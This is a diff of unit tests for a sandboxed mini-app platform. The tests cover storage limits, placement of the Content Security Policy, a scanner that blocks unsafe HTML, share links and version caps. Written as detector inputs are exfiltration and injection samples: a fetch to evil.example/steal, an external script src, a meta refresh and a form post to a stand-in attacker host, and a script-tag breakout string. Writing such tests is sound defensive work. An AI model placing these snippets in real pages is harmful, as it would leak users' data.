@@ -13,13 +13,16 @@ import {
   exportStandaloneHtml,
   getAppStorageData,
   importOsAppJson,
+  isAppVaultPersisted,
   loadApps,
+  MAX_APP_VERSIONS,
   loadPreferences,
   loadProviderConfig,
   removeAppStorageValue,
   resetVault,
   rollbackAppVersion,
   saveApp,
+  saveApps,
   savePreferences,
   saveProviderConfig,
   setAppStorageValue,
@@ -237,6 +240,30 @@ describe('createHostBridgeHandler', () => {
     expect(store.get('k')).toEqual([1, 2]);
     expect(getAppStorageData('app-a')).toEqual({});
   });
+
+  it('rejects writes past the per-app 256 KB / 200-key cap with ok:false', () => {
+    const a = setup('app-a');
+    const limitError = { ok: false, error: 'App storage limit reached (256 KB / 200 keys)' };
+
+    a.handler(message(a.win, rpc('app-a', 'storage.set', { key: 'big', value: 'x'.repeat(300 * 1024) }, 1)));
+    expect(a.win.postMessage).toHaveBeenLastCalledWith(expect.objectContaining({ requestId: 1, ...limitError }), '*');
+    expect(getAppStorageData('app-a')).toEqual({});
+
+    a.handler(message(a.win, rpc('app-a', 'storage.set', { key: 'ok', value: 'x'.repeat(200 * 1024) }, 2)));
+    expect(a.win.postMessage).toHaveBeenLastCalledWith(expect.objectContaining({ requestId: 2, ok: true }), '*');
+    a.handler(message(a.win, rpc('app-a', 'storage.set', { key: 'more', value: 'y'.repeat(60 * 1024) }, 3)));
+    expect(a.win.postMessage).toHaveBeenLastCalledWith(expect.objectContaining({ requestId: 3, ...limitError }), '*');
+    expect(Object.keys(getAppStorageData('app-a'))).toEqual(['ok']);
+
+    const b = setup('app-b');
+    for (let i = 0; i < 200; i += 1) expect(setAppStorageValue('app-b', `k${i}`, i)).toBe(true);
+    b.handler(message(b.win, rpc('app-b', 'storage.set', { key: 'k200', value: 1 }, 4)));
+    expect(b.win.postMessage).toHaveBeenLastCalledWith(expect.objectContaining({ requestId: 4, ...limitError }), '*');
+    b.handler(message(b.win, rpc('app-b', 'storage.set', { key: 'k0', value: 'updated' }, 5)));
+    expect(b.win.postMessage).toHaveBeenLastCalledWith(expect.objectContaining({ requestId: 5, ok: true }), '*');
+    expect(Object.keys(getAppStorageData('app-b'))).toHaveLength(200);
+    expect(getAppStorageData('app-b').k0).toBe('updated');
+  });
 });
 
 describe('buildSandboxedSrcDoc', () => {
@@ -256,15 +283,42 @@ describe('buildSandboxedSrcDoc', () => {
     expect(srcDoc.indexOf('window.PocketPlay')).toBeLessThan(srcDoc.indexOf('var n = 0;'));
   });
 
-  it('wraps fragments and does not let app data break out of the inline script', () => {
+  it('prefixes fragments and does not let app data break out of the inline script', () => {
     const app = makeApp('app-x', {
       versions: [makeVersion(1, '<button>Hi</button>')],
     });
     app.customization.creatorName = '</script><script>alert(1)</script>';
     const srcDoc = buildSandboxedSrcDoc(app);
     expect(srcDoc.startsWith('<!doctype html>')).toBe(true);
-    expect(srcDoc).toContain('<body><button>Hi</button></body>');
+    expect(srcDoc.endsWith('</script>\n<button>Hi</button>')).toBe(true);
     expect(srcDoc).not.toContain('</script><script>alert(1)');
+  });
+
+  it('places the CSP before a <head> hidden in a comment or attribute', () => {
+    const payloads = [
+      '<!-- <head> --><html><head><title>x</title></head><body><script>var pwn = 1;</script></body></html>',
+      '<html data-x="<head>"><head></head><body><script>var pwn = 1;</script></body></html>',
+      '<!doctype html><!-- <head> --><html data-x="<head>"><body><script>var pwn = 1;</script></body></html>',
+    ];
+    for (const html of payloads) {
+      const srcDoc = buildSandboxedSrcDoc(makeApp('app-c', { versions: [makeVersion(1, html)] }));
+      const csp = srcDoc.indexOf('<meta http-equiv="Content-Security-Policy"');
+      expect(csp).toBeGreaterThan(-1);
+      expect(srcDoc.slice(0, csp)).toBe('<!doctype html>\n<meta charset="utf-8">\n');
+      expect(csp).toBeLessThan(srcDoc.indexOf('<head>'));
+      expect(srcDoc.indexOf('window.PocketPlay')).toBeLessThan(srcDoc.indexOf('<head>'));
+      expect(srcDoc.indexOf('var pwn')).toBeGreaterThan(srcDoc.indexOf('window.PocketPlay'));
+      expect(srcDoc.match(/<!doctype/gi)).toHaveLength(1);
+
+      const standalone = exportStandaloneHtml(makeApp('app-c', { versions: [makeVersion(1, html)] }));
+      expect(standalone.indexOf('<meta http-equiv="Content-Security-Policy"')).toBeLessThan(standalone.indexOf('<head>'));
+    }
+  });
+
+  it('blocks form posts and <base> hijacking via CSP', () => {
+    const srcDoc = buildSandboxedSrcDoc(makeApp());
+    expect(srcDoc).toContain("form-action 'none'");
+    expect(srcDoc).toContain("base-uri 'none'");
   });
 
   it('uses the requested version rather than the current one', () => {
@@ -384,6 +438,9 @@ describe('verifyAndRepairToy', () => {
     ['fetch http', "<script>fetch('https://evil.example/steal');</script>", /fetch/],
     ['XMLHttpRequest', '<script>var x = new XMLHttpRequest();</script>', /XMLHttpRequest/],
     ['ad network', '<script>var u = "https://ad.doubleclick.net/x";</script>', /Ad network/],
+    ['script src after a "<" attribute', '<script data-x="<" src="https://evil.example/x.js"></script>', /External <script src>/],
+    ['meta refresh', '<meta data-x="<" http-equiv="refresh" content="0;url=https://evil.example">', /Meta refresh/],
+    ['external form action', '<form action="https://evil.example/collect"><input name="q"></form>', /Forms posting/],
   ])('blocks %s', (_name, snippet, pattern) => {
     const { report } = verifyAndRepairToy(CLEAN_HTML.replace('</body>', `${snippet}</body>`));
     expect(report.passed).toBe(false);
@@ -463,6 +520,17 @@ describe('verifyAndRepairToy', () => {
     expect(report.checks.find((c) => c.name === 'Visible UI Surface')?.passed).toBe(false);
     expect(report.score).toBeLessThan(100);
   });
+
+  it.each([
+    ['unterminated <script tags', '<script'.repeat(20_000)],
+    ['unclosed <script> blocks', '<script>'.repeat(20_000)],
+    ['unclosed <head> blocks', '<head>'.repeat(20_000)],
+    ['unclosed comments', '<!--'.repeat(20_000)],
+  ])('stays fast on adversarial input: %s', (_name, input) => {
+    const started = performance.now();
+    verifyAndRepairToy(input);
+    expect(performance.now() - started).toBeLessThan(300);
+  });
 });
 
 describe('remix codec', () => {
@@ -489,6 +557,25 @@ describe('remix codec', () => {
       expect(decoded!.currentVersion).toBe(1);
       expect(decoded!.versions[0].html).toContain('Tap Toy');
       expect(decoded!.createdAt).toBeGreaterThan(app.createdAt);
+    }
+  });
+
+  it('never builds share links on localhost or the native capacitor: origin', () => {
+    const app = makeApp();
+    const real = window.location;
+    for (const href of ['http://localhost:5173/', 'http://127.0.0.1:4173/app/', 'capacitor://localhost/']) {
+      const url = new URL(href);
+      Object.defineProperty(window, 'location', {
+        configurable: true,
+        value: { hostname: url.hostname, protocol: url.protocol, origin: url.origin, pathname: url.pathname },
+      });
+      try {
+        const link = encodeRemixUrl(app);
+        expect(link.startsWith('https://xayn0.github.io/pocketplay-os/#remix=')).toBe(true);
+        expect(link).not.toMatch(/localhost|127\.0\.0\.1/);
+      } finally {
+        Object.defineProperty(window, 'location', { configurable: true, value: real });
+      }
     }
   });
 
@@ -738,5 +825,39 @@ describe('storage vault', () => {
     deleteApp('mem');
     expect(loadApps()).toEqual([]);
     expect(getAppStorageData('mem')).toEqual({});
+  });
+
+  it('keeps the newest vault when localStorage fills up (no silent revert to an older save)', () => {
+    saveApp(makeApp('q'));
+    expect(isAppVaultPersisted()).toBe(true);
+    const spy = vi.spyOn(Storage.prototype, 'setItem').mockImplementation(() => {
+      throw new Error('QuotaExceededError');
+    });
+    try {
+      const v2 = makeApp('q', { currentVersion: 2, versions: [makeVersion(1), makeVersion(2)] });
+      saveApp(v2);
+      expect(isAppVaultPersisted()).toBe(false);
+      expect(loadApps()[0].currentVersion).toBe(2);
+      expect(loadApps()[0].versions.map((v) => v.version)).toEqual([1, 2]);
+      expect(saveApps(loadApps())).toBe(false);
+    } finally {
+      spy.mockRestore();
+    }
+    // Once space frees up, the next save persists again and clears the memory copy.
+    expect(saveApps(loadApps())).toBe(true);
+    expect(isAppVaultPersisted()).toBe(true);
+    expect(JSON.parse(localStorage.getItem('pocketplay:v1:apps')!)[0].currentVersion).toBe(2);
+  });
+
+  it('caps stored versions at 20, keeping v1, the active version and the newest', () => {
+    const versions = Array.from({ length: 30 }, (_, i) => makeVersion(i + 1));
+    saveApp(makeApp('many', { currentVersion: 5, versions }));
+    const kept = loadApps()[0].versions.map((v) => v.version);
+    expect(kept).toHaveLength(MAX_APP_VERSIONS);
+    expect(kept).toContain(1);
+    expect(kept).toContain(5);
+    expect(kept).toContain(30);
+    expect(kept).not.toContain(12);
+    expect(loadApps()[0].currentVersion).toBe(5);
   });
 });
